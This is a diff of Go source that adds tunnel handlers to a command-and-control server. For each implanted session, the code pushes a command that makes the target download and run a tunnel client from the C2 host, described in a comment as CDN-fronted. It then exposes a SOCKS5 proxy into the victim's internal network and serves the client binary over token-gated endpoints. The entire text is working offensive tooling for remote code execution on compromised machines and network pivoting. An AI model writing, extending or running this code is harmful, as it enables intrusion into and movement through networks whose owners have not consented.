@@ -743,3 +743,113 @@ func (s *Server) c2SessionsPrune(w http.ResponseWriter, r *http.Request) {
 	}
 	writeJSON(w, 200, map[string]any{"removed": n})
 }
+
+// --- intranet tunnels (SOCKS5 per session) ---
+
+func (s *Server) c2TunnelStart(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	sess, err := s.requireLiveSession(m, r.PathValue("id"))
+	if err != nil {
+		c2Error(w, err)
+		return
+	}
+	inst, err := s.m.Tunnels().StartTunnel(sess.ID)
+	if err != nil {
+		writeErr(w, 409, err.Error())
+		return
+	}
+	// figure the public base URL for bootstrap: the listener's callback config
+	// (CDN-fronted c2 hostname) when available, else the request origin.
+	base := ""
+	if l, lerr := m.DB().GetC2Listener(sess.ListenerID); lerr == nil && l != nil {
+		if host := c2.ResolveBeaconDialHost(l, "", c2.StdLogger(), l.ID); host != "" {
+			if !strings.HasPrefix(host, "http://") && !strings.HasPrefix(host, "https://") {
+				if l.Type == string(c2.ListenerTypeHTTPSBeacon) {
+					host = "https://" + host
+				} else {
+					host = "http://" + host
+				}
+			}
+			base = host
+		}
+	}
+	if base == "" {
+		scheme := "http"
+		if r.TLS != nil {
+			scheme = "https"
+		}
+		base = fmt.Sprintf("%s://%s", scheme, r.Host)
+	}
+	// push the bootstrap command through the task channel: fetch the client
+	// binary (token-gated), run it against the WS endpoint.
+	cmd := c2.BootstrapTunnelCommand(base, inst.Token, sess.OS, sess.Arch)
+	if _, err := m.EnqueueTask(c2.EnqueueTaskInput{
+		SessionID: sess.ID,
+		TaskType:  c2.TaskTypeExec,
+		Payload:   map[string]interface{}{"command": cmd, "timeout_seconds": float64(180)},
+		Source:    "manual",
+	}); err != nil {
+		_ = s.m.Tunnels().StopTunnel(sess.ID)
+		c2Error(w, err)
+		return
+	}
+	writeJSON(w, 200, map[string]any{
+		"socks_addr": fmt.Sprintf("127.0.0.1:%d", inst.SocksPort),
+		"token":      inst.Token,
+		"bootstrap":  cmd,
+	})
+}
+
+func (s *Server) c2TunnelStop(w http.ResponseWriter, r *http.Request) {
+	m := s.c2mgr(w)
+	if m == nil {
+		return
+	}
+	if _, err := s.requireLiveSession(m, r.PathValue("id")); err != nil {
+		c2Error(w, err)
+		return
+	}
+	if err := s.m.Tunnels().StopTunnel(r.PathValue("id")); err != nil {
+		writeErr(w, 404, err.Error())
+		return
+	}
+	writeJSON(w, 200, map[string]any{"ok": true})
+}
+
+// c2TunnelWS is the client's websocket entry (token-gated; NOT JWT — the
+// client on the target has no panel token).
+func (s *Server) c2TunnelWS(w http.ResponseWriter, r *http.Request) {
+	token := strings.TrimSpace(r.Header.Get("X-Tunnel-Token"))
+	if token == "" {
+		token = strings.TrimSpace(r.URL.Query().Get("token"))
+	}
+	inst := s.m.Tunnels().FindByToken(token)
+	if inst == nil {
+		writeErr(w, 404, "unknown tunnel token")
+		return
+	}
+	s.m.Tunnels().AttachWS(inst, w, r)
+}
+
+// c2TunnelClient serves the cross-compiled artex-tunnel binary (token-gated).
+func (s *Server) c2TunnelClient(w http.ResponseWriter, r *http.Request) {
+	token := strings.TrimSpace(r.Header.Get("X-Tunnel-Token"))
+	if token == "" {
+		token = strings.TrimSpace(r.URL.Query().Get("token"))
+	}
+	if s.m.Tunnels().FindByToken(token) == nil {
+		writeErr(w, 404, "unknown tunnel token")
+		return
+	}
+	name, data, err := s.m.Tunnels().ClientBinary(r.URL.Query().Get("goos"), r.URL.Query().Get("goarch"))
+	if err != nil {
+		writeErr(w, 404, err.Error())
+		return
+	}
+	w.Header().Set("Content-Disposition", fmt.Sprintf("attachment; filename=%q", name))
+	w.Header().Set("Content-Type", "application/octet-stream")
+	_, _ = w.Write(data)
+}
